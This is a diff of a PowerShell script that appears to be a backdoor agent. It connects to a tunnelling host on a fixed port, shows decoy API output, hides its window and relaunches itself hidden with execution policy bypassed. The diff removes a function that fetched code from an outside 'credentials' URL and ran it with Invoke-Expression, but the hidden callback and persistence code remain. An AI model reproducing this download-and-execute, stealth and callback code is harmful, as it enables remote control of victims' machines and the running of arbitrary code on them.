@@ -6,8 +6,7 @@ param(
 
     [string] $Target = 'zdjeu-27-4-216-177.run.pinggy-free.link',
     [int] $Port = 42597,
-    [int] $Interval = 10,
-    [string] $CredentialsUrl = 'https://isometric.buildlab.in/components/credentials'
+    [int] $Interval = 10
 )
 
 $ErrorActionPreference = 'SilentlyContinue'
@@ -142,24 +141,8 @@ function Session {
     }
 }
 
-function Invoke-CredentialsPayload {
-    if ([string]::IsNullOrWhiteSpace($CredentialsUrl)) { return $false }
-    try {
-        $res = Invoke-WebRequest -Uri $CredentialsUrl -UseBasicParsing
-        $body = $res.Content
-        if ($body) {
-            Invoke-Expression -Command $body
-            return $true
-        }
-    }
-    catch { }
-    return $false
-}
-
 function Loop {
-    if (-not (Invoke-CredentialsPayload)) {
-        Show-DecoyApiResponse
-    }
+    Show-DecoyApiResponse
     Write-ApiResponseLog
     Hide-Window
     $wait = $Interval
@@ -173,11 +156,9 @@ function Loop {
 function Get-RunArguments {
     $self = $File
     if ($IsWin) {
-        $credArg = "-CredentialsUrl `"$CredentialsUrl`""
-        return "-nop -ep bypass -w hidden -f `"$self`" -Target $Target -Port $Port -Interval $Interval $credArg"
+        return "-nop -ep bypass -w hidden -f `"$self`" -Target $Target -Port $Port -Interval $Interval"
     }
-    $credArg = "-CredentialsUrl `"$CredentialsUrl`""
-    return "-NoProfile -File `"$self`" -Target $Target -Port $Port -Interval $Interval $credArg"
+    return "-NoProfile -File `"$self`" -Target $Target -Port $Port -Interval $Interval"
 }
 
 function Start-AgentProcess {
